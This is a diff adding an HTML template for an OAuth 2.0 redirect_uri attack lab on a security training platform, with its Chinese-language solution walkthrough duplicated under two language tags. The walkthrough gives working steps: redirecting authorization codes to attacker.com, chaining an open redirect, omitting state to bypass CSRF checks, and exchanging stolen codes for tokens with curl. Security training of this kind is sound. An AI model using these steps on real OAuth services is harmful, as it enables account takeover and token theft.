@@ -1,0 +1,163 @@
+{% extends "base.html" %}
+{% block title %}OAuth 2.0 攻击 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  {% with messages = get_flashed_messages(with_categories=true) %}
+    {% if messages %}{% for category, msg in messages %}
+      <div class="alert-{{ category if category in ['success','warning','error'] else 'success' }} mb-4 text-sm font-mono">{{ msg }}</div>
+    {% endfor %}{% endif %}
+  {% endwith %}
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-3" data-i18n="oauth_flow">授权流程</h2>
+    <p class="text-xs text-gray-400 mb-3" data-i18n="oauth_flow_desc">点击下方按钮启动 OAuth 2.0 授权流程。服务器将携带授权码重定向至回调地址。</p>
+
+    <div class="rounded-lg px-3 py-2.5 mb-3 overflow-x-auto"
+         style="background:rgba(0,0,0,.35);border:1px solid rgba(255,255,255,.08)">
+      <code class="text-xs font-mono break-all" style="color:var(--hl-primary)">/oauth/authorize?client_id=hacklabs-app&amp;redirect_uri={{ target_base }}/oauth/callback&amp;state=abc123&amp;scope=read</code>
+    </div>
+
+    <form method="GET" action="/oauth/authorize" class="inline">
+      <input type="hidden" name="client_id" value="hacklabs-app">
+      <input type="hidden" name="redirect_uri" value="{{ target_base }}/oauth/callback">
+      <input type="hidden" name="state" value="abc123">
+      <input type="hidden" name="scope" value="read">
+      <button type="submit" class="btn-primary" data-i18n="oauth_start_btn">开始授权流程</button>
+    </form>
+  </div>
+
+  {% if token_data %}
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-3" data-i18n="oauth_token">访问令牌</h2>
+    <div class="rounded-lg px-3 py-2.5 mb-3 overflow-x-auto"
+         style="background:rgba(0,0,0,.35);border:1px solid rgba(255,255,255,.08)">
+      <code class="text-xs font-mono break-all" style="color:var(--hl-primary)">{{ token }}</code>
+    </div>
+    <div class="mt-3 text-xs text-gray-400" data-i18n="oauth_userinfo_hint">
+      使用此令牌访问受保护资源：
+      <pre class="mt-1 rounded px-2 py-1.5 text-xs font-mono overflow-x-auto"
+         style="background:rgba(0,0,0,.35);border:1px solid rgba(255,255,255,.08)">curl {{ target_base }}/oauth/userinfo -H "Authorization: Bearer {{ token }}"</pre>
+    </div>
+  </div>
+  {% endif %}
+
+  <div class="hl-card mb-4">
+    <h2 class="font-semibold text-sm mb-3" data-i18n="oauth_how">OAuth redirect_uri 攻击原理</h2>
+    <p class="text-xs text-gray-400 leading-relaxed mb-2" data-i18n="oauth_how_desc"></p>
+    <ol class="text-xs text-gray-400 space-y-1 list-decimal list-inside">
+      <li data-i18n="oauth_step1">用户在合法应用中点击"授权"</li>
+      <li data-i18n="oauth_step2">攻击者拦截请求并替换 redirect_uri</li>
+      <li data-i18n="oauth_step3">授权码被发送到攻击者的服务器</li>
+      <li data-i18n="oauth_step4">攻击者用授权码换取访问令牌</li>
+      <li data-i18n="oauth_step5">攻击者访问受害者的资源</li>
+    </ol>
+  </div>
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单模式 — 开放 redirect_uri（接受任意 URI）</h3>
+    <p>授权服务器接受任何 redirect_uri 而不进行验证。授权码会被发送到攻击者指定的任何地址。</p>
+    <ol>
+      <li>使用 Burp Suite 拦截授权请求，并更改 redirect_uri：
+        <pre>{{ target_base }}/oauth/authorize?client_id=hacklabs-app&amp;redirect_uri=http://attacker.com/steal&amp;state=abc123&amp;scope=read</pre>
+      </li>
+      <li>授权码到达 attacker.com。用它换取令牌：
+        <pre>curl -X POST {{ target_base }}/oauth/token \
+  -d "code=CODE&amp;client_id=hacklabs-app&amp;client_secret=app-secret-123&amp;redirect_uri=http://attacker.com/steal"</pre>
+      </li>
+      <li>用令牌访问受保护资源：
+        <pre>curl {{ target_base }}/oauth/userinfo -H "Authorization: Bearer TOKEN"</pre>
+      </li>
+    </ol>
+
+    <h3>中等模式 — 域名已验证，绕过路径</h3>
+    <p>仅检查域名，未检查完整路径。使用相同域名，但使用不同的路径。</p>
+    <ol>
+      <li>更改 redirect_uri 的路径，但保持允许的域名：
+        <pre>{{ target_base }}/oauth/authorize?client_id=hacklabs-app&amp;redirect_uri={{ target_base }}/evil-path&amp;state=abc123&amp;scope=read</pre>
+      </li>
+      <li>或与允许域名上的开放重定向组合：
+        <pre>redirect_uri={{ target_base }}/open_redirect?url=http://attacker.com</pre>
+      </li>
+      <li>授权码到达受控路径。从日志/请求头中提取，然后按简单模式步骤操作。</li>
+    </ol>
+
+    <h3>困难模式 — 精确白名单，绕过 state</h3>
+    <p>redirect_uri 必须完全匹配。与开放重定向组合，或删除 state 参数以绕过 CSRF 检查。</p>
+    <ol>
+      <li>白名单 URI 指向 /oauth/callback。如果 /open_redirect 接受任意 URL，可进行组合：
+        <pre># 首先检查服务器上是否存在开放重定向：
+curl "{{ target_base }}/open_redirect?url=http://attacker.com"
+
+# 如果存在，将其作为中间环节：
+# /oauth/callback 重定向 → /open_redirect → attacker.com</pre>
+      </li>
+      <li>绕过 state CSRF：有些服务器在未发送 state 参数时会跳过验证：
+        <pre>{{ target_base }}/oauth/authorize?client_id=hacklabs-app&amp;redirect_uri={{ target_base }}/oauth/callback&amp;scope=read
+# 注意：没有 state 参数</pre>
+      </li>
+      <li>交换获得的授权码：
+        <pre>curl -X POST {{ target_base }}/oauth/token \
+      -d "code=CODE&amp;client_id=hacklabs-app&amp;client_secret=app-secret-123&amp;redirect_uri={{ target_base }}/oauth/callback"</pre>
+      </li>
+    </ol>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">jwt.io</span> <span class="tools-badge">OAuth2 Proxied</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>简单模式 — 开放 redirect_uri（接受任意 URI）</h3>
+    <p>授权服务器接受任何 redirect_uri 而不进行验证。授权码会被发送到攻击者指定的任何地址。</p>
+    <ol>
+      <li>使用 Burp Suite 拦截授权请求，并更改 redirect_uri：
+        <pre>{{ target_base }}/oauth/authorize?client_id=hacklabs-app&amp;redirect_uri=http://attacker.com/steal&amp;state=abc123&amp;scope=read</pre>
+      </li>
+      <li>授权码到达 attacker.com。用它换取令牌：
+        <pre>curl -X POST {{ target_base }}/oauth/token \
+  -d "code=CODE&amp;client_id=hacklabs-app&amp;client_secret=app-secret-123&amp;redirect_uri=http://attacker.com/steal"</pre>
+      </li>
+      <li>用令牌访问受保护资源：
+        <pre>curl {{ target_base }}/oauth/userinfo -H "Authorization: Bearer TOKEN"</pre>
+      </li>
+    </ol>
+
+    <h3>中等模式 — 域名已验证，绕过路径</h3>
+    <p>仅检查域名，未检查完整路径。使用相同域名，但使用不同的路径。</p>
+    <ol>
+      <li>更改 redirect_uri 的路径，但保持允许的域名：
+        <pre>{{ target_base }}/oauth/authorize?client_id=hacklabs-app&amp;redirect_uri={{ target_base }}/evil-path&amp;state=abc123&amp;scope=read</pre>
+      </li>
+      <li>或与允许域名上的开放重定向组合：
+        <pre>redirect_uri={{ target_base }}/open_redirect?url=http://attacker.com</pre>
+      </li>
+      <li>授权码到达受控路径。从日志/请求头中提取，然后按简单模式步骤操作。</li>
+    </ol>
+
+    <h3>困难模式 — 精确白名单，绕过 state</h3>
+    <p>redirect_uri 必须完全匹配。与开放重定向组合，或删除 state 参数以绕过 CSRF 检查。</p>
+    <ol>
+      <li>白名单 URI 指向 /oauth/callback。如果 /open_redirect 接受任意 URL，可进行组合：
+        <pre># 首先检查服务器上是否存在开放重定向：
+curl "{{ target_base }}/open_redirect?url=http://attacker.com"
+
+# 如果存在，将其作为中间环节：
+# /oauth/callback 重定向 → /open_redirect → attacker.com</pre>
+      </li>
+      <li>绕过 state CSRF：有些服务器在未发送 state 参数时会跳过验证：
+        <pre>{{ target_base }}/oauth/authorize?client_id=hacklabs-app&amp;redirect_uri={{ target_base }}/oauth/callback&amp;scope=read
+# 注意：没有 state 参数</pre>
+      </li>
+      <li>交换获得的授权码：
+        <pre>curl -X POST {{ target_base }}/oauth/token \
+      -d "code=CODE&amp;client_id=hacklabs-app&amp;client_secret=app-secret-123&amp;redirect_uri={{ target_base }}/oauth/callback"</pre>
+      </li>
+    </ol>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span> <span class="tools-badge">jwt.io</span> <span class="tools-badge">OAuth2 Proxied</span></div>
+  </div>
+</div>
+{% endblock %}
